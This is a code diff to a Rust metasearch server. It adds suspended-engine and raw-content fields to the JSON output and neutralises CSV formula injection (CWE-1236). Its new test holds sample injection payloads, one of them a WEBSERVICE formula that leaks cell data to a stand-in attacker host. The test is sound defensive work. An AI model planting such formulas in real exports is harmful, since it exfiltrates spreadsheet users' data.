@@ -4,7 +4,7 @@
 use axum::http::header;
 use axum::response::{IntoResponse, Response};
 
-use super::AppState;
+use super::{AppState, SuspendedEngineView};
 use crate::aggregator::SearchResponse;
 use crate::engine::util::encode;
 
@@ -12,14 +12,20 @@ use crate::engine::util::encode;
 /// The exact JSON document of upstream's `get_json_response`.
 ///
 /// Only upstream's fields are emitted, which is what a SearXNG client expects.
+/// `suspended_engines` is a rustxng extra (reason and remaining time of a
+/// suspended engine) and is left out while the list is empty, so an instance
+/// without suspensions keeps the upstream shape.
 /// The richer response (timings, counters, engine data) is served with
 /// `format=json&full=1` through [`json_response_full`].
-pub fn upstream_json(response: &SearchResponse) -> serde_json::Value {
+pub fn upstream_json(
+    response: &SearchResponse,
+    suspended: &[SuspendedEngineView],
+) -> serde_json::Value {
     let results: Vec<serde_json::Value> = response
         .results
         .iter()
         .map(|result| {
-            serde_json::json!({
+            let mut object = serde_json::json!({
                 "url": result.url,
                 "template": format!("{}.html", result.template.as_str()),
                 "engine": result.engine,
@@ -43,7 +49,33 @@ pub fn upstream_json(response: &SearchResponse) -> serde_json::Value {
                     .map(|(key, value)| format!("{key}: {value}"))
                     .collect::<Vec<_>>()
                     .join(" | "),
-            })
+            });
+            if let Some(raw) = &result.raw_content {
+                object["raw_content"] = serde_json::json!(raw);
+                if let Some(truncated) = result.raw_content_truncated {
+                    object["raw_content_truncated"] = serde_json::json!(truncated);
+                }
+            }
+            // 蒸留（上流超え）: 転載統合と関連性スコア。
+            // SearXNG の JSON には無い項目。値があるときだけ出す。
+            if let Some(rel) = result.relevance_score {
+                object["relevance_score"] = serde_json::json!(rel);
+            }
+            if !result.merged_sources.is_empty() {
+                object["merged_sources"] = serde_json::json!(result.merged_sources);
+            }
+            if let Some(family) = &result.source_family {
+                object["source_family"] = serde_json::json!(family);
+            }
+            // The status explains a missing or degraded body, so it is
+            // reported even when `raw_content` is absent.
+            if let Some(status) = &result.raw_content_status {
+                object["raw_content_status"] = serde_json::json!(status);
+            }
+            if let Some(error) = &result.raw_content_error {
+                object["raw_content_error"] = serde_json::json!(error);
+            }
+            object
         })
         .collect();
     let answers: Vec<serde_json::Value> = response
@@ -55,25 +87,13 @@ pub fn upstream_json(response: &SearchResponse) -> serde_json::Value {
         .unresponsive_engines
         .iter()
         .map(|engine| {
-            let mut text = match engine.error_type.as_str() {
-                "timeout" => "Timeout",
-                "access denied" => "Access denied",
-                "captcha" => "CAPTCHA",
-                "too many requests" => "Too many requests",
-                "http error" => "HTTP error",
-                "parsing error" => "Parsing error",
-                _ => "Unexpected error",
-            }
-            .to_string();
-            if engine.suspended {
-                text = format!("Suspended: {text}");
-            }
+            let text = crate::aggregator::unresponsive_text(&engine.error_type, engine.suspended);
             (engine.engine.clone(), text)
         })
         .collect();
     unresponsive.sort();
 
-    serde_json::json!({
+    let mut value = serde_json::json!({
         "query": response.query,
         "results": results,
         "answers": answers,
@@ -81,13 +101,20 @@ pub fn upstream_json(response: &SearchResponse) -> serde_json::Value {
         "infoboxes": response.infoboxes,
         "suggestions": response.suggestions,
         "unresponsive_engines": unresponsive,
-    })
+    });
+    if !suspended.is_empty() {
+        value["suspended_engines"] = serde_json::json!(suspended);
+    }
+    value
 }
 
 /// The rich JSON response (upstream fields plus rustxng extras) for
 /// `format=json&full=1`.
-pub fn json_response_full(response: &SearchResponse) -> serde_json::Value {
-    let mut value = upstream_json(response);
+pub fn json_response_full(
+    response: &SearchResponse,
+    suspended: &[SuspendedEngineView],
+) -> serde_json::Value {
+    let mut value = upstream_json(response, suspended);
     if let Some(object) = value.as_object_mut() {
         object.insert("search_query".into(), response.search_query.clone().into());
         object.insert(
@@ -186,8 +213,19 @@ pub fn csv_response(response: &SearchResponse) -> Response {
         .into_response()
 }
 
+/// Leading characters that make a spreadsheet read the cell as a formula.
+const FORMULA_PREFIXES: [char; 4] = ['=', '+', '-', '@'];
+
 fn csv_field(value: &str) -> String {
-    format!("\"{}\"", value.replace('"', "\"\""))
+    // Quoting keeps the CSV structure; it does not stop a spreadsheet from
+    // evaluating a cell that starts with a formula character (CWE-1236). The
+    // apostrophe makes the cell text without changing the visible value.
+    let neutralized = if value.starts_with(FORMULA_PREFIXES) || value.starts_with(['\t', '\r']) {
+        format!("'{value}")
+    } else {
+        value.to_string()
+    };
+    format!("\"{}\"", neutralized.replace('"', "\"\""))
 }
 
 /// `format=rss`: an RSS 2.0 feed with one item per result.
@@ -275,6 +313,80 @@ mod tests {
     use super::*;
 
     #[test]
+    fn both_json_forms_report_raw_content_truncation() {
+        let query =
+            crate::query::Query::parse("test", &crate::engine::EngineRegistry::default(), &[]);
+        let mut response = crate::aggregator::SearchResponse::new(&query);
+        let mut result = crate::results::SearchResult::new("https://example.org/", "source");
+        result.raw_content = Some("shortened page".into());
+        result.raw_content_truncated = Some(true);
+        response.results.push(result);
+        for value in [
+            upstream_json(&response, &[]),
+            json_response_full(&response, &[]),
+        ] {
+            assert_eq!(value["results"][0]["raw_content_truncated"], true);
+        }
+        response.results[0].raw_content = None;
+        assert!(
+            upstream_json(&response, &[])["results"][0]
+                .get("raw_content_truncated")
+                .is_none()
+        );
+    }
+
+    #[test]
+    fn both_json_forms_report_raw_content_status_and_error() {
+        let query =
+            crate::query::Query::parse("test", &crate::engine::EngineRegistry::default(), &[]);
+        let mut response = crate::aggregator::SearchResponse::new(&query);
+        let mut failed = crate::results::SearchResult::new("https://example.org/a", "failed");
+        failed.raw_content_status = Some("fetch_failed".into());
+        failed.raw_content_error = Some("connection refused".into());
+        let mut skipped = crate::results::SearchResult::new("https://example.org/b", "skipped");
+        skipped.raw_content_status = Some("not_requested".into());
+        let mut read = crate::results::SearchResult::new("https://example.org/c", "read");
+        read.raw_content = Some("page text".into());
+        read.raw_content_status = Some("ok".into());
+        response.results.extend([failed, skipped, read]);
+        for value in [
+            upstream_json(&response, &[]),
+            json_response_full(&response, &[]),
+        ] {
+            let results = &value["results"];
+            // A result without a body still says why.
+            assert!(results[0].get("raw_content").is_none());
+            assert_eq!(results[0]["raw_content_status"], "fetch_failed");
+            assert_eq!(results[0]["raw_content_error"], "connection refused");
+            assert_eq!(results[1]["raw_content_status"], "not_requested");
+            assert!(results[1].get("raw_content_error").is_none());
+            assert_eq!(results[2]["raw_content"], "page text");
+            assert_eq!(results[2]["raw_content_status"], "ok");
+            assert!(results[2].get("raw_content_error").is_none());
+        }
+    }
+
+    #[test]
+    fn json_without_raw_content_request_has_no_status_fields() {
+        let query =
+            crate::query::Query::parse("test", &crate::engine::EngineRegistry::default(), &[]);
+        let mut response = crate::aggregator::SearchResponse::new(&query);
+        response.results.push(crate::results::SearchResult::new(
+            "https://example.org/",
+            "plain",
+        ));
+        for value in [
+            upstream_json(&response, &[]),
+            json_response_full(&response, &[]),
+        ] {
+            let result = value["results"][0].as_object().unwrap();
+            assert!(!result.contains_key("raw_content"));
+            assert!(!result.contains_key("raw_content_status"));
+            assert!(!result.contains_key("raw_content_error"));
+        }
+    }
+
+    #[test]
     fn the_upstream_json_has_only_upstream_fields() {
         use crate::aggregator::SearchResponse;
         use crate::engine::EngineRegistry;
@@ -287,7 +399,7 @@ mod tests {
             "https://example.com/a",
             "A",
         ));
-        let value = upstream_json(&response);
+        let value = upstream_json(&response, &[]);
         let mut keys: Vec<&String> = value.as_object().unwrap().keys().collect();
         keys.sort();
         assert_eq!(
@@ -306,6 +418,37 @@ mod tests {
     }
 
     #[test]
+    fn suspended_engines_are_reported_only_when_present() {
+        use crate::aggregator::SearchResponse;
+        use crate::engine::EngineRegistry;
+        use crate::query::Query;
+        use crate::settings::Settings;
+        let registry = EngineRegistry::from_settings(&Settings::defaults()).unwrap();
+        let query = Query::parse("rust", &registry, &[]);
+        let response = SearchResponse::new(&query);
+
+        let plain = upstream_json(&response, &[]);
+        assert!(
+            plain.get("suspended_engines").is_none(),
+            "no suspensions keeps the upstream shape"
+        );
+
+        let suspended = vec![SuspendedEngineView {
+            engine: "duckduckgo".into(),
+            reason: "captcha".into(),
+            seconds_remaining: 42,
+        }];
+        for value in [
+            upstream_json(&response, &suspended),
+            json_response_full(&response, &suspended),
+        ] {
+            assert_eq!(value["suspended_engines"][0]["engine"], "duckduckgo");
+            assert_eq!(value["suspended_engines"][0]["reason"], "captcha");
+            assert_eq!(value["suspended_engines"][0]["seconds_remaining"], 42);
+        }
+    }
+
+    #[test]
     fn the_full_json_adds_the_counters() {
         use crate::aggregator::SearchResponse;
         use crate::engine::EngineRegistry;
@@ -314,7 +457,7 @@ mod tests {
         let registry = EngineRegistry::from_settings(&Settings::defaults()).unwrap();
         let query = Query::parse("rust", &registry, &[]);
         let response = SearchResponse::new(&query);
-        let value = json_response_full(&response);
+        let value = json_response_full(&response, &[]);
         assert!(value.get("timings").is_some());
         assert!(value.get("number_of_results").is_some());
     }
@@ -327,6 +470,26 @@ mod tests {
     #[test]
     fn csv_fields_are_quoted() {
         assert_eq!(csv_field("a \"b\" c"), "\"a \"\"b\"\" c\"");
+    }
+
+    #[test]
+    fn csv_fields_cannot_start_a_formula() {
+        // A spreadsheet evaluates a quoted cell that starts with one of these,
+        // so the value is neutralised instead of merely quoted (CWE-1236).
+        for payload in [
+            "=WEBSERVICE('http://attacker.example/?leak='&A1)",
+            "+1+1",
+            "-1+1",
+            "@SUM(A1)",
+            "\t=1+1",
+            "\r=1+1",
+        ] {
+            let field = csv_field(payload);
+            let expected = format!("\"'{}", payload.replace('"', "\"\"")) + "\"";
+            assert_eq!(field, expected, "{payload}");
+        }
+        // Ordinary text keeps its exact value.
+        assert_eq!(csv_field("plain title"), "\"plain title\"");
     }
 
     #[test]
